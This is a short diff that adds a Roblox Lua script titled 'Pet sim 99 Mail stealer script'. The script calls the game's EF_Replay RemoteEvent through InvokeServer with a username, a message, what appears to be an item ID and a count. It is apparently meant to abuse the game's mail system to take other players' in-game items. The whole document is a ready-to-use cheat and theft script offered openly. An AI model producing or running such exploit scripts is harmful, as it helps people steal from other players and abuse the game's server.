@@ -1,0 +1,9 @@
+Pet sim 99 Mail stealer script
+
+local Event = game:GetService("ReplicatedStorage").Network.EF_Replay
+Event:InvokeServer(
+"Julian_557860",
+"Hihi",
+"e4d01fdd9f7d477398b8bfab7f56",
+1
+)
